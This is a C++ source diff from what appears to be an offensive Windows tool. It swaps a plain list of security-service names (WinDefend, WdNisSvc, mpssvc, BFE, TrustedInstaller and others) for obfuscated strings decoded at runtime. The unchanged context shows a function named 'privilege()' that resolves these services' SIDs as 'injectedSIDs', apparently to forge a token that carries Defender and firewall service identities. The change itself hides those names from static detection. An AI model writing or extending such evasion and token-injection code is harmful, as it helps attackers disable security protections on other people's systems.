@@ -10,18 +10,36 @@
 #include <iostream>
 
 #include "api_resolver.h"
+#include "obfuscated_string.h"
 
 namespace {
 
-const std::vector<std::wstring> targetServices = {
-        L"NT SERVICE\\TrustedInstaller",
-        L"NT SERVICE\\WinDefend",
-        L"NT SERVICE\\WdNisSvc",
-        L"NT SERVICE\\SecurityHealthService",
-        L"NT SERVICE\\mpssvc",
-        L"NT SERVICE\\wscsvc",
-        L"NT SERVICE\\BFE"
-};
+constexpr rpc::api::ObfuscatedAscii kTargetTrustedInstaller{
+    "NT SERVICE\\TrustedInstaller"};
+constexpr rpc::api::ObfuscatedAscii kTargetWinDefend{
+    "NT SERVICE\\WinDefend"};
+constexpr rpc::api::ObfuscatedAscii kTargetWdNisSvc{
+    "NT SERVICE\\WdNisSvc"};
+constexpr rpc::api::ObfuscatedAscii kTargetSecurityHealth{
+    "NT SERVICE\\SecurityHealthService"};
+constexpr rpc::api::ObfuscatedAscii kTargetMpssvc{
+    "NT SERVICE\\mpssvc"};
+constexpr rpc::api::ObfuscatedAscii kTargetWscsvc{
+    "NT SERVICE\\wscsvc"};
+constexpr rpc::api::ObfuscatedAscii kTargetBfe{
+    "NT SERVICE\\BFE"};
+
+const std::vector<std::wstring>& TargetServices() {
+    static const std::vector<std::wstring> services = {
+        rpc::api::DecodeWideString(kTargetTrustedInstaller),
+        rpc::api::DecodeWideString(kTargetWinDefend),
+        rpc::api::DecodeWideString(kTargetWdNisSvc),
+        rpc::api::DecodeWideString(kTargetSecurityHealth),
+        rpc::api::DecodeWideString(kTargetMpssvc),
+        rpc::api::DecodeWideString(kTargetWscsvc),
+        rpc::api::DecodeWideString(kTargetBfe)};
+    return services;
+}
 
 } // namespace
 
@@ -116,7 +134,7 @@ HANDLE privilege() {
 
     // 6. Resolve SIDs for target services.
     std::vector<PSID> injectedSIDs;
-    for (const auto& svc : targetServices) {
+    for (const auto& svc : TargetServices()) {
         PSID pSid = GetSidForService(svc);
         if (pSid) {
             injectedSIDs.push_back(pSid);
